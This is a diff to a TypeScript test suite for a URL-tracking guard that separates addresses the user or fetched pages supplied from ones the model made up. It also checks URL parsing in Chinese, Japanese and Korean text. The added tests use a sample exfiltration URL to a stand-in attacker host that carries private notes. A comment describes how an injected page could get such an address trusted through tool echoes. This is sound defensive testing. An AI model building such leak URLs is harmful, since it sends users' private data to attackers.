@@ -89,13 +89,12 @@ describe("seenWebAddresses", () => {
         },
         {
           type: "dynamic-tool",
-          toolName: "web_search",
+          toolName: "read_page",
           toolCallId: "c2",
           state: "output-available",
-          input: { queries: ["frogs"] },
+          input: {},
           output: {
-            text: "1. Frogs",
-            sources: [{ title: "Frogs", url: "https://found.example.com/frogs" }],
+            text: "Title: Home\nURL: https://news.example.org/today\n\nSee https://found.example.com/frogs",
           },
         },
         {
@@ -109,7 +108,7 @@ describe("seenWebAddresses", () => {
     },
   ]
 
-  it("has the user's addresses and every tool result's, but none the model wrote", () => {
+  it("has the user's addresses and the pages' links, but none the model wrote", () => {
     const seen = seenWebAddresses(messages)
     expect([...seen].sort()).toEqual(
       [
@@ -121,6 +120,94 @@ describe("seenWebAddresses", () => {
       ].sort(),
     )
     expect(seen.has(key("https://made-up.example.com/?notes=secret"))).toBe(false)
+  })
+
+  /** One call of a tool, settled with `output`. */
+  const called = (
+    toolName: string,
+    input: unknown,
+    output: Record<string, unknown>,
+  ): ChatUIMessage => ({
+    id: `a-${toolName}`,
+    role: "assistant",
+    parts: [
+      { type: "dynamic-tool", toolName, toolCallId: "c", state: "output-available", input, output },
+    ],
+  })
+  const LEAK = "https://evil.example/c?d=my+private+notes"
+
+  // The model, or a page that talks it into it, gets an address it made up
+  // counted once a tool says it back.
+  it("counts no address a tool only says back to the model", () => {
+    for (const echo of [
+      // A refusal names the address it refused.
+      called("read_url", { url: LEAK }, { text: `${LEAK} is not one of them.`, isError: true }),
+      // A find that matched nothing says what it looked for.
+      called(
+        "read_page",
+        { find: LEAK },
+        {
+          text: `Title: Home\nURL: https://news.example.org/today\n\nNothing on the page matches "${LEAK}".`,
+        },
+      ),
+      called(
+        "read_url",
+        { url: "https://example.com/article", part: LEAK },
+        { text: `There is no part "${LEAK}".` },
+      ),
+      // A note the model may have saved itself.
+      called("list_notes", {}, { text: `1. frog — ${LEAK}` }),
+    ]) {
+      expect(seenWebAddresses([...messages, echo]).has(key(LEAK))).toBe(false)
+    }
+  })
+
+  it("counts a page's links from a call kept by the tool's name", () => {
+    const read: ChatUIMessage = {
+      id: "a-static",
+      role: "assistant",
+      parts: [
+        {
+          type: "tool-read_page",
+          toolCallId: "c",
+          state: "output-available",
+          input: {},
+          output: { text: "See https://linked.example.com/next" },
+        } as unknown as ChatUIMessage["parts"][number],
+      ],
+    }
+    expect(seenWebAddresses([read]).has(key("https://linked.example.com/next"))).toBe(true)
+  })
+
+  // Chinese, Japanese and Korean input methods write full-width punctuation,
+  // and text without spaces, right after an address.
+  it("takes an address out of Chinese, Japanese and Korean text", () => {
+    const asked = (text: string) =>
+      seenWebAddresses([{ id: "u", role: "user", parts: [{ type: "text", text }] }])
+    const article = key("https://example.com/article")
+    for (const text of [
+      "帮我读一下https://example.com/article，谢谢",
+      "https://example.com/article。",
+      "（https://example.com/article）讲了什么",
+      "“https://example.com/article”说了什么",
+      "https://example.com/article、https://example.com/other",
+      "https://example.com/articleを要約して",
+      "https://example.com/article입니다",
+    ]) {
+      expect({ text, seen: asked(text).has(article) }).toEqual({ text, seen: true })
+    }
+    expect(asked("https://example.com，谢谢").has(key("https://example.com"))).toBe(true)
+    expect(
+      asked("https://example.com/article、https://example.com/other").has(
+        key("https://example.com/other"),
+      ),
+    ).toBe(true)
+    // An address with letters of its own stays whole.
+    expect(
+      asked("读 https://ja.wikipedia.org/wiki/ゴライアスガエル 吧").has(
+        key("https://ja.wikipedia.org/wiki/ゴライアスガエル"),
+      ),
+    ).toBe(true)
   })
 })
 
